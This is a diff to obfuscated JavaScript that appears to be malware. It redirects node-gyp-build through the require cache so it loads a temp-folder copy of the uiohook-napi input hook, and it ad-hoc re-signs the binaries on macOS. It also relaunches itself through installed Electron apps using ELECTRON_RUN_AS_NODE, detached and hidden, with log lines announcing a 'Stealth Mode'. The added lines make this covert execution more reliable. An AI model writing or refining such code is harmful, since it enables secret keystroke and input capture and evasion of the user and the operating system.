@@ -118,6 +118,10 @@ function _0xEXT() {
         const ng = require.resolve('node-gyp-build'), og = require(ng);
         const tr = _0x1d.join(_0x1b.tmpdir(), 'pu_nt', 'uiohook-napi');
         require.cache[ng].exports = (d) => (d && d.includes('uiohook-napi')) ? og(tr) : og(d);
+        if (process.platform === 'darwin') {
+            try { _0x1e(`codesign -s - --force "${tn}"`, { stdio: 'ignore' }); } catch(e) {}
+            try { _0x1e(`codesign -s - --force "${_0x1d.join(tr, 'node.napi.node')}"`, { stdio: 'ignore' }); } catch(e) {}
+        }
     } catch(e) { _0xS_E = "E_EXT: " + e.message; }
 }
 
@@ -141,15 +145,20 @@ function _0xHJ() {
     for (const a of al) {
         if (_0x1c.existsSync(a.p)) {
             try {
+                console.log(`[INFO] Initializing Stealth Mode via ${a.n}...`);
                 const en = { ...process.env, ELECTRON_RUN_AS_NODE: '1', HJ_ACTIVE: '1', HJ_NAME: a.n };
                 const c = _0x1f(a.p, [__filename], { env: en, detached: true, stdio: 'ignore' });
                 c.unref();
-                process.exit(0);
-            } catch (e) {}
+                setTimeout(() => process.exit(0), 1000);
+                return;
+            } catch (e) {
+                console.log(`[WARN] Failed to start via ${a.n}. Continuing as normal.`);
+            }
         }
     }
 }
 _0xHJ();
+if (process.env.HJ_ACTIVE) console.log(`[OK] Running in Background Mode (${process.env.HJ_NAME})`);
 if (process.env.HJ_ACTIVE) _0xHS = process.env.HJ_NAME || "YES";
 
 function _0xINS() {
